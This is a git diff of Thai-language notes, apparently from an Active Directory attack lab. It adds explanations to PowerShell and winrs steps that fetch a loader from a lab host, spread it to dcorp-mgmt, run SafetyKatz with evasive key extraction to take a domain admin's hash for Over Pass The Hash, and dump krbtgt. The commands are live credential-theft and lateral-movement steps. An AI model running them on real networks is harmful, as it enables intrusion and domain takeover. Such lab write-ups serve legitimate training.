@@ -12,10 +12,12 @@ winrs -r:dcorp-mgmt cmd /c "set username"
 ![[Pasted image 20260824104726.png]]
 เรามีสิทธิ์ remote ไปที่ mgmt
 
+โหลด Loader ไปไว้ที่ ci-admin
 ```powershell
 iwr http://172.16.100.68/Loader.exe -OutFile C:\Users\Public\Loader.exe #ci-admin
 ```
 
+ก็อปไปวางที่ mgmt ต่อ
 ```powershell
 echo F | xcopy C:\Users\Public\Loader.exe \\dcorp-mgmt\C$\Users\Public\Loader.exe
 ```
@@ -31,6 +33,7 @@ $null | winrs -r:dcorp-mgmt "netsh interface portproxy add v4tov4 listenport=808
 $null | winrs -r:dcorp-mgmt "cmd /c C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/SafetyKatz.exe sekurlsa::evasive-keys exit"
 ```
 
+เราก็ได้ hash ของ svcadmin มาเราจะเอาไปทำ Over Pass The Hash ต่อเพราะ svcadmin คือ DA
 ![[Pasted image 20260824125835.png]]
 
 run as administrator (john) แล้วรันคำสั่งด้านล่าง
@@ -54,7 +57,7 @@ asktgt          = ขอ TGT จาก KDC
 winrs -r:dcorp-dc cmd /c "set username && set computername"
 ```
 ![[Pasted image 20260824134647.png]]
-เราเป็น DA แล้ว
+เรามีตั๋วของ DA แล้ว
 
 Dump แค่ krbtgt
 ```Powershell
@@ -67,7 +70,11 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-
 ```
 ![[Pasted image 20260824230621.png]]
 
-เป็นที่มาของ Flag
+```
+
+```
+
+เป็นที่มาของ [[Flag 10-17]]
 
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
